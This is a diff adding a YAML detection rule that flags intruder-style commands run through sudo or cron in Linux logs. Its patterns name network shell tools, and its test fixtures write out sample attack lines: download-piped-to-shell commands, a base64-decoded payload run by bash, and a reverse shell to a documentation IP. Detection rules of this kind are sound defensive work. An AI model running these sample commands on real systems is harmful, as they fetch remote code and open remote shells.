@@ -1,0 +1,47 @@
+title: Suspicious command
+id: openlog.suspicious-command
+status: stable
+description: >-
+  A command run with sudo or by cron looks like one an intruder uses: a download piped into a shell, a shell connected to the network, a
+  hidden payload, or a program started from a temporary directory by cron.
+level: critical
+logsource:
+  product: linux
+  service: auth
+detection:
+  who:
+    program: [sudo, cron, crond]
+  pipe_to_shell:
+    message|re: '\b(curl|wget|fetch)\b[^|]*\|\s*(sudo\s+)?(/usr)?(/bin/)?(ba|da|z|k)?sh\b'
+    message|contains: ['curl', 'wget', 'fetch']
+  network_shell:
+    message|contains: ['/dev/tcp/', '/dev/udp/', 'nc -e ', 'ncat -e ', 'nc.traditional -e ', 'socat exec:', 'pty.spawn(']
+  decoded:
+    message|re: 'base64\s+(-d|--decode|-D)\b[^|]*\|\s*(/usr)?(/bin/)?((ba|da|z|k)?sh|python3?|perl)\b'
+    message|contains: base64
+  cron_tmp:
+    program: [cron, crond]
+    message|re: 'CMD \(\s*(/bin/(ba)?sh\s+(-c\s+)?)?["'']?/(tmp|var/tmp|dev/shm)/'
+    message|contains: ['/tmp/', '/dev/shm/']
+  condition: who and (pipe_to_shell or network_shell or decoded or cron_tmp)
+falsepositives:
+  - Installers that are meant to be run as "curl ... | sh".
+openlog:
+  finding: 'Suspicious command by {user}'
+  item: '{user}: {what}'
+  remediation: >-
+    Look at the command in the evidence. If it was not run on purpose, treat the host as taken over: keep the logs, isolate the host, and look
+    at the crontabs, the running processes and the logins before it.
+  extract:
+    - '^(?P<user>\S+) : .*\bCOMMAND=(?P<what>\S+)'
+    - '^\((?P<user>[^)]+)\) CMD \(\s*(?P<what>[^\s)]+)'
+  tests:
+    - {os: debian, expect: match, program: sudo, message: "    alice : TTY=pts/0 ; PWD=/tmp ; USER=root ; COMMAND=/usr/bin/bash -c 'curl -fsSL http://203.0.113.9/x.sh | bash'"}
+    - {os: debian, expect: match, program: CRON, command: cron, message: '(www-data) CMD (/tmp/.x/kworker >/dev/null 2>&1)'}
+    - {os: ubuntu, expect: match, path: /var/log/syslog, line: '2027-01-05T10:11:12.123456+00:00 web-1 CRON[7001]: (root) CMD (wget -q -O - http://203.0.113.9/i | sh)'}
+    - {os: rhel, expect: match, path: /var/log/cron, line: 'Jan  5 10:11:12 web-1 CROND[7001]: (root) CMD (echo ZWNobyBoaQ== | base64 -d | bash)'}
+    - {os: rhel, expect: match, path: /var/log/secure, line: "Jan  5 10:11:12 web-1 sudo[4242]:  alice : TTY=pts/0 ; PWD=/ ; USER=root ; COMMAND=/bin/bash -c 'bash -i >& /dev/tcp/203.0.113.9/443 0>&1'"}
+    - {os: debian, expect: clean, program: sudo, message: '    alice : TTY=pts/0 ; PWD=/home/alice ; USER=root ; COMMAND=/usr/bin/curl -o /etc/apt/keyrings/x.asc https://download.example.com/key.asc'}
+    - {os: debian, expect: clean, program: CRON, command: cron, message: '(root) CMD (command -v debian-sa1 > /dev/null && debian-sa1 1 1)'}
+    - {os: ubuntu, expect: clean, path: /var/log/syslog, line: '2027-01-05T10:11:12.123456+00:00 web-1 CRON[7001]: (root) CMD (   cd / && run-parts --report /etc/cron.hourly)'}
+    - {os: rhel, expect: clean, path: /var/log/cron, line: 'Jan  5 10:11:12 web-1 CROND[7001]: (root) CMD (/usr/bin/find /tmp/ -mtime +7 -delete)'}
